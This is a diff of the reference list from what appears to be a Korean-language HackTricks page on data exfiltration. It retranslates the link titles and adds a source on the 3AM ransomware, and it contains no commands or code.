-- [1] [Windows로 파일 전송하기](https://chryzsh.gitbooks.io/pentestbook/content/transfering_files_to_windows.html)
-- [2] [Google Public DNS - DNS-over-HTTPS (DoH)](https://developers.google.com/speed/public-dns/docs/doh)
-- [3] [Rclone `crypt` backend](https://rclone.org/crypt/)
+- [1] [Windows로 파일 전송](https://chryzsh.gitbooks.io/pentestbook/content/transfering_files_to_windows.html)
+- [2] [Google 공개 DNS - DNS-over-HTTPS(DoH)](https://developers.google.com/speed/public-dns/docs/doh)
+- [3] [Rclone `crypt` 백엔드](https://rclone.org/crypt/)
 - [4] [goshs](https://github.com/patrickhener/goshs)
 - [5] [C2로서의 Discord와 남겨진 캐시 증거](https://www.pentestpartners.com/security-blog/discord-as-a-c2-and-the-cached-evidence-left-behind/)
-- [6] [Discord Webhooks – Webhook 실행](https://discord.com/developers/docs/resources/webhook#execute-webhook)
-- [7] [Discord Forensic Suite (캐시 파서)](https://github.com/jwdfir/discord_cache_parser)
-- [8] [사전 서명된 URL로 객체 업로드하기 - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
-- [9] [QUIC-Exfil: 데이터 유출 공격을 수행하기 위한 QUIC의 Server Preferred Address 기능 악용](https://arxiv.org/abs/2505.05292)
-- [10] [Put Blob (REST API) - Azure Storage](https://learn.microsoft.com/en-us/rest/api/storageservices/put-blob)
+- [6] [Discord Webhooks – 웹훅 실행](https://discord.com/developers/docs/resources/webhook#execute-webhook)
+- [7] [Discord 포렌식 도구 모음(캐시 파서)](https://github.com/jwdfir/discord_cache_parser)
+- [8] [사전 서명된 URL로 객체 업로드 - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
+- [9] [QUIC-Exfil: 서버 선호 주소 기능을 악용한 데이터 유출 공격](https://arxiv.org/abs/2505.05292)
+- [10] [Put Blob(REST API) - Azure Storage](https://learn.microsoft.com/en-us/rest/api/storageservices/put-blob)
 - [11] [Rclone 문서](https://rclone.org/docs/#configuration-encryption)
 - [12] [RubyHack – RubyGems 및 RubyDoc 조사](https://www.rubyhack.ai/)
-- [13] [JFrog Security Research – GemStuffer 분석](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
+- [13] [JFrog 보안 연구 – GemStuffer 분석](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
 - [14] [RubyGems.org API – gem 및 webhook 메서드](https://guides.rubygems.org/rubygems-org-api/)
+- [15] [Bitdefender – 유럽 학교를 강타한 3AM](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
 
 {{#include ../banners/hacktricks-training.md}}
